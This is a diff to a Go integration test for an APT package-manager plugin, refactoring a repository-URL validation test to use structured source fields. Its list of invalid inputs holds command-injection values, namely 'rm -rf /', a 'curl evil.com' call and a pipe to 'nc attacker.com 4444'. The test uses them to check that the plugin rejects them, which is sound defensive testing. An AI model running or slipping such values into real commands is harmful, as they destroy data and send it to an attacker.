@@ -5,7 +5,6 @@ package main_test
 import (
 	"context"
 	"os"
-	"path/filepath"
 	"time"
 
 	. "github.com/onsi/ginkgo/v2"
@@ -128,23 +127,23 @@ var _ = Describe("APT Package Manager Integration Tests", func() {
 
 	Describe("Repository Management Flow", func() {
 		It("should validate repository URLs", func() {
-			invalidRepos := []string{
+			invalidURIs := []string{
 				"invalid-repo-format",
-				"deb ; rm -rf /",
-				"deb https://evil.com/repo && curl evil.com",
-				"deb https://evil.com/repo | nc attacker.com 4444",
+				"https://evil.com/repo; rm -rf /",
+				"https://evil.com/repo && curl evil.com",
+				"https://evil.com/repo | nc attacker.com 4444",
 			}
 
-			keyPath := filepath.Join(tmpDir, "test-key.gpg")
-			sourceFile := filepath.Join(tmpDir, "test-repo.list")
-
-			for _, repo := range invalidRepos {
+			for _, uri := range invalidURIs {
 				_, err := sdktest.RunProvider(ctx, plugin, sdktest.NewRequest("add-repository").
 					Item(main.APTItem{
-						KeyURL:     "https://example.com/key.gpg",
-						KeyPath:    keyPath,
-						SourceLine: repo,
-						SourceFile: sourceFile,
+						Sources: []main.APTSource{{
+							Name:           "test-repo",
+							URI:            uri,
+							Suites:         []string{"stable"},
+							KeyURL:         "https://example.com/key.gpg",
+							KeyFingerprint: "7F38BBB59D064DBCB3D84D725612B36462313325",
+						}},
 					}).Build())
 				Expect(err).To(HaveOccurred())
 			}
